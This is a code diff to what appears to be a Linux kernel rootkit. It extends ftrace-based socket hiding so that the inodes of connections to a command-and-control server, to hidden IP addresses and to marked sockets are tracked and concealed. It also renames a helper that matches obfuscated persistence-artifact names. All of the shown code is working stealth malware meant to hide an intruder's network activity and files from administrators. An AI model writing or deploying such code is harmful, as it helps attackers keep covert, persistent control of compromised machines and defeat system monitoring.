@@ -5,6 +5,7 @@
 #include "../ftrace/hook_helper.h"
 #include <linux/unix_diag.h>
 #include "../include/audit.h"
+#include "../include/hidden_inodes.h"
 #include "../include/hidden_pids.h"
 #include "../include/selfdefense.h"
 #include <net/af_unix.h>
@@ -152,6 +153,27 @@ static notrace bool unix_diag_name_hidden(const struct nlmsghdr *nlh)
     return false;
 }
 
+/* Register the socket inode in the raw hidden-socket table when the network
+ * classifier hides this sock (e.g. a UDP bind on the hidden port).  Do not
+ * use audit.c's hidden_socket_inodes: that set also contains every socket
+ * owned by hidden/child PIDs, so reusing it in seq_fdinfo_open would deny
+ * the control sockets of a probe running under a hidden process. */
+static notrace void nch_track_hidden_sock(struct sock *sk)
+{
+    struct socket *sock;
+    struct file *filp;
+
+    if (!sk)
+        return;
+    sock = READ_ONCE(sk->sk_socket);
+    if (!sock)
+        return;
+    filp = READ_ONCE(sock->file);
+    if (!filp)
+        return;
+    nch_hidden_ino_add_sock(file_inode(filp));
+}
+
 static notrace bool should_hide_sock(struct sock *sk)
 {
     struct inet_sock *inet;
@@ -199,17 +221,23 @@ static notrace bool should_hide_sock(struct sock *sk)
                           (ipv6_addr_any(&sk->sk_v6_rcv_saddr) ||
                            ipv6_addr_any(&sk->sk_v6_daddr));
         }
-        if (peer_is_c2 || peer_is_any)
+        if (peer_is_c2 || peer_is_any) {
+            nch_track_hidden_sock(sk);
             return true;
+        }
     }
     if (sk->sk_family == AF_INET) {
-        if (is_hidden_ipv4(inet->inet_saddr) || is_hidden_ipv4(inet->inet_daddr))
+        if (is_hidden_ipv4(inet->inet_saddr) || is_hidden_ipv4(inet->inet_daddr)) {
+            nch_track_hidden_sock(sk);
             return true;
+        }
     }
 
     if (sk->sk_family == AF_INET6) {
-        if (is_hidden_ipv6(&sk->sk_v6_rcv_saddr) || is_hidden_ipv6(&sk->sk_v6_daddr))
+        if (is_hidden_ipv6(&sk->sk_v6_rcv_saddr) || is_hidden_ipv6(&sk->sk_v6_daddr)) {
+            nch_track_hidden_sock(sk);
             return true;
+        }
     }
 
     /* v8.11 (F14): match by dynamic C2 IP:port stored at trigger time.
@@ -220,13 +248,17 @@ static notrace bool should_hide_sock(struct sock *sk)
         u16 c2port = READ_ONCE(nch_c2_dport);
         if (c2addr && c2port &&
             (inet->inet_daddr == c2addr || inet->inet_saddr == c2addr) &&
-            (inet->inet_dport == c2port || inet->inet_sport == c2port))
+            (inet->inet_dport == c2port || inet->inet_sport == c2port)) {
+            nch_track_hidden_sock(sk);
             return true;
+        }
     }
 
     /* sk_mark set by trace.c:on_inet_sock_state at ESTABLISHED/CLOSE — fast path. */
-    if ((READ_ONCE(sk->sk_mark) & NCH_SK_MARK) == NCH_SK_MARK)
+    if ((READ_ONCE(sk->sk_mark) & NCH_SK_MARK) == NCH_SK_MARK) {
+        nch_track_hidden_sock(sk);
         return true;
+    }
 
     return false;
 }
@@ -1205,16 +1237,16 @@ static asmlinkage long (*orig_raw_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_icmp_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_netlink_seq_show)(struct seq_file *seq, void *v);
 
-/* Match a decoded token prefix of @len bytes anywhere in @path.  Used for
+/* Match a decoded token prefix of @len bytes anywhere in @name.  Used for
  * 59-blk-cache, which is the shared prefix of the two persistence artifact
  * names nch_paf_3()/nch_paf_4(). */
-static notrace bool unix_has_token_prefix(const char *path, const char *tok,
-                                          size_t len)
+static notrace bool nch_has_tok_prefix(const char *name, const char *tok,
+                                       size_t len)
 {
-    if (!path || !tok || !len)
+    if (!name || !tok || !len)
         return false;
-    for (; *path; path++)
-        if (strncmp(path, tok, len) == 0)
+    for (; *name; name++)
+        if (strncmp(name, tok, len) == 0)
             return true;
     return false;
 }
@@ -1236,7 +1268,7 @@ static notrace bool unix_artifact_substring(const char *path)
         strstr(path, nch_paf_2()) || strstr(path, nch_paf_5()) ||
         strstr(path, nch_paf_6()))
         return true;
-    return unix_has_token_prefix(path, nch_paf_3(), 12);
+    return nch_has_tok_prefix(path, nch_paf_3(), 12);
 }
 
 /* One bound address, either namespace:
